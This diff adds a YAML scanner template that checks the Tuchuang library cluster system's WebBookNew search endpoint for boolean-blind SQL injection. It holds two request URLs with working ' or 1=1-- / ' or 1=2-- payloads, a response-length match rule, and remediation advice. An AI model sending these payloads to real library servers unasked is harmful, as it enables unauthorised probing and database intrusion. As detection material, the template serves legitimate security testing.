@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0185
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /interlib/websearch/WebBookNew?cmdACT=search_BookNew&showpage=1&filter=''+or+1=1--+
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第一步（真条件）：语料原始载荷（含恒真条件，如 1=1）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /interlib/websearch/WebBookNew?cmdACT=search_BookNew&showpage=1&filter=''+or+1=2--+
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第二步（假条件）：把恒真条件机械改造成恒假条件（如 1=1→1=2）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: expr
+    ResponseIndex: 1
+    Target: body
+    Condition: ""
+    Content: abs(sub(len(GetRespBody(0)), len(GetRespBody(1)))) > 20
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - info-leak
+  - csrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 广州图书馆集群系统WebBookNew存在SQL注入漏洞
+    Description: |-
+      图创图书馆集群管理系统/interlib/websearch/WebBookNew存在SQL注入漏洞，攻击者可利用漏洞获取数据库敏感信息
+      【判定依据（布尔盲注）】第二步把载荷里的恒真条件改造成恒假条件（如 `1=1`→`1=2`），两次响应体长度差超过 20 字节即判定——真假条件的差异只体现在页面内容上，长度差是最稳的信号。
+      页面含随机内容（时间戳/广告/CSRF token）时长度天然抖动，会误报；阈值不宜过小；建议人工复核命中证据里的两次响应。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限。
+    AffectedProducts: 指纹：body="interlib"
+  en:
+    Name: Guangzhou Library Cluster System WebBookNew SQL Injection Vulnerability
+    Description: |-
+      The Tuchuang Library Cluster Management System /interlib/websearch/WebBookNew has a SQL injection vulnerability; attackers can exploit the vulnerability to obtain sensitive database information
+      [Judgment basis (boolean blind)] The second step turns the always-true condition in the payload into an always-false one (e.g., `1=1`→`1=2`); it is judged positive when the difference between the two response body lengths exceeds 20 bytes — the true/false difference manifests only in page content, and the length difference is the most reliable signal.
+      When the page contains random content (timestamps/ads/CSRF tokens), the length fluctuates naturally and false positives can occur; the threshold should not be too small; it is recommended to manually review the two responses in the matched evidence.
+    Solution: Use parameterized queries/prepared statements; validate input with type checks and whitelists; use least-privilege database accounts.
+    AffectedProducts: 'Fingerprint: body="interlib"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
